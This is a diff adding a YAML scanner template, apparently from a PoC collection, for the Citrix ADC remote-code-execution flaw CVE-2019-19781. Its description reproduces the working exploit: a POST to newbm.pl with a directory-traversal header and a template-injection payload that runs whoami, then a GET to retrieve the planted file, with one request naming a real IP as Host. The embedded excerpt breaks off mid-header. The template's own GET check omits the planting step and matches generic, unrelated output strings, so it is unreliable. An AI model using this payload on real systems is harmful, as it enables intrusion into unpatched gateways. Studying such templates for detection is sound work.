@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-6160'
+Name: 'Citrix 远程命令执行漏洞 CVE-2019-19781'
+CVEId: 'CVE-2019-19781'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/vpns/portal/15ffbdca.xml'
+    Headers: |-
+      Accept: */*
+      User-Agent: python-requests/2.23.0
+      NSC_NONCE: nsroot
+      NSC_USER: nsroot
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Citrix 远程命令执行漏洞 CVE-2019-19781
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECitrix 远程命令执行漏洞 CVE-2019-19781%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3ECitrix ADC（NetScalers）中的目录穿越错误，这个错误会调用perl脚本，perl脚本用于将XML格式的文件附加到受害计算机，因此产生远程执行代码。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ECitrix NetScaler ADC and NetScaler Gateway version 10.5
+  Citrix ADC and NetScaler Gateway version 11.1 , 12.0 , 12.1
+  Citrix ADC and Citrix Gateway version 13.0
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E访问 https://target-ip 或 http://target-ip登录系统，默认用户和密码登录：nsroot/nsroot。%3C/p%3E
+  %3Cp%3E利用目录穿越写入命令语句到newbm.pl文件中：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /vpns/portal/scripts/newbm.pl HTTP/1.1
+  Host: target-ip
+  Connection: close
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  User-Agent: python-requests/2.23.0
+  NSC_NONCE: nsroot
+  NSC_USER: ../../../netscaler/portal/templates/15ffbdca
+  Content-Length: 89
+  url=http://example.com&title=15ffbdca&desc=[% template.new('BLOCK' = 'print `whoami`') %]
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664997658647.png" alt="image"%3E%3C/p%3E
+  %3Cp%3EGET方式访问写入的xml文件：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /vpns/portal/15ffbdca.xml HTTP/1.1
+  Host: 50.202.211.151
+  Connection: close
+  Accept-En
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11826）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111826
+  https://github.com/mpgn/CVE-2019-19781
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664997658647.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719664997121521.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Citrix 远程命令执行漏洞 CVE-2019-19781
+    Description: |
+      【语料描述】Citrix 远程命令执行漏洞 CVE-2019-19781
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECitrix 远程命令执行漏洞 CVE-2019-19781%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3ECitrix ADC（NetScalers）中的目录穿越错误，这个错误会调用perl脚本，perl脚本用于将XML格式的文件附加到受害计算机，因此产生远程执行代码。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ECitrix NetScaler ADC and NetScaler Gateway version 10.5
+      Citrix ADC and NetScaler Gateway version 11.1 , 12.0 , 12.1
+      Citrix ADC and Citrix Gateway version 13.0
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E访问 https://target-ip 或 http://target-ip登录系统，默认用户和密码登录：nsroot/nsroot。%3C/p%3E
+      %3Cp%3E利用目录穿越写入命令语句到newbm.pl文件中：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /vpns/portal/scripts/newbm.pl HTTP/1.1
+      Host: target-ip
+      Connection: close
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      User-Agent: python-requests/2.23.0
+      NSC_NONCE: nsroot
+      NSC_USER: ../../../netscaler/portal/templates/15ffbdca
+      Content-Length: 89
+      url=http://example.com&title=15ffbdca&desc=[% template.new('BLOCK' = 'print `whoami`') %]
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664997658647.png" alt="image"%3E%3C/p%3E
+      %3Cp%3EGET方式访问写入的xml文件：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /vpns/portal/15ffbdca.xml HTTP/1.1
+      Host: 50.202.211.151
+      Connection: close
+      Accept-En
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11826）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11826)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11826). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
